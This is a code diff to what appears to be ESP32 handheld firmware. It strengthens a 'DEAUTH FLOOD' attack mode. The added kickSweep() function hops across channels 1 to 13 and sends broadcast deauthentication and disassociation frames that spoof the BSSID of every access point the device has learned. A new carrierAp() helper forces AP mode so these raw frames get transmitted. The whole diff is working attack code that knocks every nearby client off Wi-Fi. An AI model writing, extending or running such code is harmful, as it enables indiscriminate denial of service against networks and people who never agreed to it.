@@ -410,6 +410,16 @@ int currentClientCount() {
 
 // Raw management TX. In APSTA the STA interface can reject frames while the
 // softAP owns the radio, so fall back to the AP interface before giving up.
+void carrierAp() {
+  wifi_mode_t wm = WIFI_MODE_NULL;
+  esp_wifi_get_mode(&wm);
+  if (wm == WIFI_MODE_AP || wm == WIFI_MODE_APSTA) return;
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("_", nullptr, 1, 1, 0);
+  delay(60);
+  esp_wifi_set_ps(WIFI_PS_NONE);
+}
+
 bool rawTx(const uint8_t *f, int len) {
   // Pick the interface that actually owns the radio. In AP/APSTA the STA
   // interface can report success while silently dropping management frames,
@@ -548,6 +558,52 @@ uint32_t kickEveryAp(uint16_t &seq, int budget) {
   return sent;
 }
 
+// Broadcast sweep over every learned AP, one channel at a time. The radio
+// needs a moment to settle after a channel change, so a tight per-channel
+// burst beats retuning for every frame.
+uint32_t kickSweep(uint16_t &seq, uint32_t &sweeps) {
+  ApEntry snap[MAX_APS];
+  int n;
+  portENTER_CRITICAL(&gApMux);
+  n = gApCount;
+  memcpy(snap, gAps, sizeof(ApEntry) * n);
+  portEXIT_CRITICAL(&gApMux);
+
+  static const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  static const uint8_t reason = 0x07;
+  uint32_t sent = 0;
+
+  for (uint8_t ch = 1; ch <= 13; ch++) {
+    bool tuned = false;
+    for (int i = 0; i < n; i++) {
+      if (snap[i].ch != ch) continue;
+      if (!tuned) {
+        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+        gSniffCh = ch;
+        delayMicroseconds(1500);
+        tuned = true;
+      }
+      uint8_t de[26] = {0xC0, 0x00};
+      memcpy(de + 4, bcast, 6);
+      memcpy(de + 10, snap[i].bssid, 6);
+      memcpy(de + 16, snap[i].bssid, 6);
+      uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+      de[22] = (uint8_t)(sc & 0xFF);
+      de[23] = (uint8_t)(sc >> 8);
+      de[24] = reason;
+      rawTx(de, sizeof(de));
+      de[0] = 0xA0;
+      sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+      de[22] = (uint8_t)(sc & 0xFF);
+      de[23] = (uint8_t)(sc >> 8);
+      rawTx(de, sizeof(de));
+      sent += 2;
+    }
+  }
+  sweeps++;
+  return sent;
+}
+
 void deauthAll(UI &ui) {
   TFT_eSPI &t = ui.tft();
   int W = t.width();
@@ -556,6 +612,7 @@ void deauthAll(UI &ui) {
   WiFi.disconnect();
   delay(100);
   esp_wifi_start();
+  carrierAp();
 
   t.fillScreen(C_BG);
   ui.header("DEAUTH FLOOD", true);
@@ -570,6 +627,8 @@ void deauthAll(UI &ui) {
   uint32_t frames = 0;
   uint32_t lastDraw = 0;
   uint32_t lastAtk = 0;
+  uint32_t lastSweep = 0;
+  uint32_t sweeps = 0;
   uint32_t lastHop = 0;
   uint8_t hop = 1;
   int peak = 0;
@@ -583,6 +642,13 @@ void deauthAll(UI &ui) {
     if (millis() - lastHop > 90) {
       lastHop = millis();
       hop = (hop >= 13) ? 1 : hop + 1;
+      esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
+      gSniffCh = hop;
+    }
+
+    if (millis() - lastSweep > 250) {
+      lastSweep = millis();
+      frames += kickSweep(seq, sweeps);
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
       gSniffCh = hop;
     }
@@ -604,10 +670,11 @@ void deauthAll(UI &ui) {
       snprintf(buf, sizeof(buf), "clients: %d", n);
       t.drawString(buf, 12, 82, 2);
       t.setTextColor(C_AMBER, C_BG);
-      snprintf(buf, sizeof(buf), "disassoc: %lu", (unsigned long)frames);
+      snprintf(buf, sizeof(buf), "frames: %lu", (unsigned long)frames);
       t.drawString(buf, 12, 108, 2);
       t.setTextColor(C_MUTED, C_BG);
-      snprintf(buf, sizeof(buf), "ch %d  peak %d", hop, peak);
+      snprintf(buf, sizeof(buf), "ch %d  aps %d  peak %d", hop,
+               (int)gApCount, peak);
       t.drawString(buf, 12, 136, 1);
       if (n == 0) {
         t.setTextColor(C_AMBER, C_BG);
